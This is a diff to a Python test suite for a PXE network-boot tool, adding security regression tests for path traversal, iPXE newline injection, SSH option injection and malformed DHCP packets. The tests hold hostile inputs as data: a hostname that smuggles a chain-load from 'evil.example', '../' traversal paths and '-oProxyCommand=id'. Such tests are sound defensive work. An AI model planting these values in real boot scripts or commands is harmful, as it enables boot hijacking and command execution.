@@ -16,7 +16,8 @@ PKG_ROOT = Path(__file__).resolve().parents[1]
 if str(PKG_ROOT) not in sys.path:
     sys.path.insert(0, str(PKG_ROOT))
 
-from awboot.cli import build_pxe_kickstart, main as cli_main  # noqa: E402
+from awboot.cli import build_pxe_kickstart  # noqa: E402
+from awboot.cli import main as cli_main  # noqa: E402
 from awboot.http_server import BootHTTPServer  # noqa: E402
 from awboot.models import (  # noqa: E402
     PXE_ARCH_AARCH64_HTTP,
@@ -649,4 +650,93 @@ def test_build_pxe_kickstart_seeds_setup_json_v2() -> None:
     assert "/etc/awnix/setup.json" in ks
     assert '"version": 2' in ks
     assert "chmod 0644 /etc/awnix/setup.json" in ks
+
+
+def test_verify_image_files_blocks_sibling_prefix_and_rootfs_traversal(tmp_path: Path) -> None:
+    art = tmp_path / "artifacts"
+    sibling = tmp_path / "artifacts_evil"
+    art.mkdir()
+    sibling.mkdir()
+    (sibling / "secret").write_bytes(b"SECRET")
+    store = BootStore(tmp_path / "awboot.db")
+    store.register_image(
+        BootImage(
+            name="evil",
+            arch=Arch.X86_64,
+            kernel="../artifacts_evil/secret",
+            rootfs_url="../artifacts_evil/secret",
+            sha256="0" * 64,
+        )
+    )
+    res = store.verify_image_files("evil", art)
+    assert res["ok"] is False
+    errors = {c["artifact"]: c.get("error") for c in res["checks"]}
+    assert errors["kernel"] == "path escapes artifacts_dir"
+    assert errors["rootfs"] == "path escapes artifacts_dir"
+
+
+def test_claim_pxe_once_is_atomic(tmp_path: Path) -> None:
+    store = BootStore(tmp_path / "awboot.db")
+    store.register_image(BootImage(name="img1", arch=Arch.X86_64, kernel="vmlinuz"))
+    store.upsert_host(
+        HostRecord(
+            mac="02:00:5e:00:53:cc",
+            hostname="atomic-box",
+            arch=Arch.X86_64,
+            image_name="img1",
+            state=HostState.PXE_ONCE,
+        )
+    )
+    first = store.claim_pxe_once("02:00:5e:00:53:cc", last_ip="10.0.0.5")
+    second = store.claim_pxe_once("02:00:5e:00:53:cc", last_ip="10.0.0.6")
+    assert first is not None and first.state == HostState.INSTALLING
+    assert second is None
+
+
+def test_ipxe_sanitizes_newlines_and_reimage_blocks_ssh_option_injection() -> None:
+    from awboot.ipxe import render_ipxe
+
+    host = HostRecord(
+        mac="02:00:5e:00:53:dd",
+        hostname="box\nchain http://evil.example/boot.ipxe",
+        arch=Arch.X86_64,
+        image_name="img1",
+        state=HostState.PXE_ONCE,
+        extra_kargs="quiet\nshell",
+    )
+    img = BootImage(name="img1", arch=Arch.X86_64, kernel="vmlinuz")
+    script = render_ipxe(host, img, base_url="http://127.0.0.1:8141")
+    for ln in script.splitlines():
+        assert not ln.startswith("chain http://evil.example")
+        assert ln != "shell"
+
+    from awboot.reimage import ReimageSpec, run_remote_reimage
+
+    with pytest.raises(ValueError, match="invalid ssh_target"):
+        run_remote_reimage(ReimageSpec(ssh_target="-oProxyCommand=id", image="img:latest"))
+
+
+def test_proxydhcp_empty_opt53_and_long_bootfile() -> None:
+    from awboot.proxydhcp import DHCP_MAGIC_COOKIE, build_proxy_reply, parse_pxe_packet
+
+    hdr = bytearray(236)
+    hdr[0] = 1  # BOOTREQUEST
+    hdr[1] = 1
+    hdr[2] = 6
+    # Option 53 with length 0 must not raise IndexError
+    pkt = bytes(hdr) + DHCP_MAGIC_COOKIE + bytes([53, 0, 255])
+    assert parse_pxe_packet(pkt) is None
+
+    with pytest.raises(ValueError, match="255-byte"):
+        build_proxy_reply(
+            {
+                "msg_type": 1,
+                "is_http_boot": True,
+                "xid": b"\x01\x02\x03\x04",
+                "flags": 0,
+                "chaddr": b"\x02\x00\x5e\x00\x53\xee",
+            },
+            server_ip="127.0.0.1",
+            bootfile="a" * 260,
+        )
 
